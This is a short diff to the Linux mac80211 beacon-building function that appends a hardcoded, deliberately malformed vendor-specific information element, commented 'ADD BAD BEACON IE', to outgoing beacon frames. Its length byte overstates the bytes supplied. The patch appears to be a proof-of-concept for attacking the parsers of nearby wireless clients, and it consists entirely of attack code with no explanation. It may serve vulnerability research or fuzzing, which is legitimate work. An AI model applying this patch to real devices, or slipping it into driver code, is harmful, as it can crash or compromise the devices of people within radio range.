@@ -2356,6 +2356,9 @@ struct sk_buff *ieee80211_beacon_get_tim(struct ieee80211_hw *hw,
 			if (beacon->tail)
 				memcpy(skb_put(skb, beacon->tail_len),
 				       beacon->tail, beacon->tail_len);
+			// ADD BAD BEACON IE
+			memcpy(skb_put(skb, 12),
+			       "\xdd\x0b\0\x17\xf2\x01\0\x01\x01\0\0\0", 12);
 		} else
 			goto out;
 	} else if (sdata->vif.type == NL80211_IFTYPE_ADHOC) {
